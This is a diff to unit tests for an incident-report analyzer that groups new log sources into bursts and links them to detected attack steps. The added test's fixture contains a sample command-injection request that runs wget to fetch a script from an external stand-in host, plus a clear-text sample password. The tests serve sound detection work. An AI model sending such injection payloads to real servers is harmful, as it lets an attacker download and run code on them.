@@ -167,7 +167,9 @@ class IncidentReportTest(unittest.TestCase):
                 ctx = text[text.find("Context"):text.find("Indicators")]
                 self.assertIn("Event spike", ctx)
                 self.assertIn("New source", ctx)
-                self.assertIn("the context table", self.summary_of(text))
+                change = next(x for x in self.summary_of(text).splitlines() if "Changes in the period" in x)
+                self.assertIn("C1", change)
+                self.assertIn("C2", change)
 
     def test_context_detail_does_not_repeat_the_when_column(self):
         # field digest v8: "+X | ... | first event <time>, N h after the period starts; ..."
@@ -582,6 +584,37 @@ class NoLinkTest(unittest.TestCase):
         # generic: an investigation without commands or credentials says so in one line, no empty answers
         self.assertIn("Not seen: commands, credentials in clear.", sit)
         self.assertNotIn("Commands:", sit)
+
+    def test_changes_are_told_as_bursts_holding_the_steps(self):
+        # owner, shapes #1, 2026-12-10: the activity centres on when new logs appeared and a window that stayed very
+        # active; "16 sources started or spiked; they are not attack patterns" hid that steps 1-8 came from them
+        from voyager.analyzers import incident
+        H = 3600
+
+        def new(src, h, active=1):
+            return {"id": src, "rule": "timeline.new", "title": "New source", "source": src, "t0": h * H,
+                    "t1": 600 * H - 1, "count": 7, "sev": "medium", "criterion": "", "detail": "", "active": active}
+
+        def step(i, rule, title, src, h):
+            return {"id": f"d{i}", "rule": rule, "title": title, "source": src, "t0": h * H, "t1": None, "count": 1,
+                    "sev": "high", "criterion": "", "detail": "", "hits": [i]}
+        res = {"period": [0, 600 * H - 1],
+               "hits": [{"t": 245 * H + 960, "host": "vault-01", "raw": "password=Winter2026x"},
+                        {"t": 369 * H, "host": "web-01", "raw": f"GET /x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"}],
+               "findings": [new("vault", 245), new("syslog", 263), new("nginx", 263), new("waf", 263),
+                            new("audit", 360), new("logs", 369, active=161), new("late", 532),
+                            step(0, "leak.secret", "Credential in clear", "vault", 245),
+                            step(1, "web.cmd", "Command injection", "logs", 369)]}
+        line = dict(incident.summary(res, incident.build(res, set())))["Changes in the period"]
+        self.assertIn("7 sources appeared in 4 bursts", line)
+        self.assertIn(f"{incident.when(245 * H)} (C1, where step 1 was seen)", line)
+        self.assertIn(f"{incident.when(263 * H)} (C2, C3, C4)", line)
+        self.assertIn(f"{incident.when(360 * H)} to {incident.when(369 * H)} (C5, C6, where step 2 was seen)", line)
+        self.assertIn("busy from then on: C6 (events in 161 of the 231 hours after it appeared)", line)
+        self.assertNotIn("not attack patterns", line)
+        crit = dict(incident.scope(res, incident.build(res, set())))["Criterion: Changes in the period"]
+        self.assertIn("less than 12 hours apart", crit)
+        self.assertIn("at least half", crit)
 
     def test_context_only_action_does_not_point_at_steps(self):
         # generic: an investigation with spikes but no attack steps has no "steps above" to blame
